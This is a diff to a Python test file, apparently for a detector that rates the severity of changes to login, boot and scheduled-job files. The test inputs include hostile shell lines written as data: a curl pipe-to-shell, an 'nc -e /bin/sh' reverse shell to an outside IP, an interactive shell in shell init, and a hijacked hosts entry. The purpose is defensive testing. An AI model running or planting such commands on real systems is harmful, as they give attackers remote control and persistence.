@@ -71,13 +71,17 @@ class Severity(unittest.TestCase):
         self.assertEqual(change("udev", "", 'SUBSYSTEM=="net", NAME="eth9"\n').sev, "med")
 
     def test_login_and_boot_scripts(self):
-        self.assertEqual(change("motd", "#!/bin/sh\necho hola\n", "#!/bin/sh\necho hola\ncurl x|sh\n").sev, "high")
+        self.assertEqual(change("motd", "#!/bin/sh\necho hola\n", "#!/bin/sh\necho hola\n/usr/local/bin/x\n").sev,
+                         "high")
+        # descargar y ejecutar (o abrir un canal hacia fuera) en algo que se ejecuta solo: crítico (señuelo, B83)
+        self.assertEqual(change("motd", "#!/bin/sh\necho hola\n", "#!/bin/sh\necho hola\ncurl x|sh\n").sev, "crit")
         self.assertEqual(change("initramfs", "", "copy_exec /tmp/x\n").sev, "high")
         self.assertEqual(change("nss", "passwd: files\n", "passwd: files evil\n").sev, "high")
         self.assertEqual(change("user_shell_init", "alias ll='ls -l'\n", "alias ll='ls -l'\nsh -i\n").sev, "med")
         self.assertEqual(change("hosts", "127.0.0.1 localhost\n", "127.0.0.1 localhost\n6.6.6.6 deb.debian.org\n").sev,
                          "med")
-        self.assertEqual(change("at_jobs", None, "nc -e /bin/sh 1.2.3.4 9\n").sev, "high")
+        self.assertEqual(change("at_jobs", None, "nc -e /bin/sh 1.2.3.4 9\n").sev, "crit")    # un canal hacia fuera
+        self.assertEqual(change("at_jobs", None, "/usr/local/bin/report\n").sev, "high")
         self.assertEqual(change("anacron", "", "1 5 job /tmp/x\n").sev, "high")
 
     def test_a_user_unit_is_persistence_without_root(self):
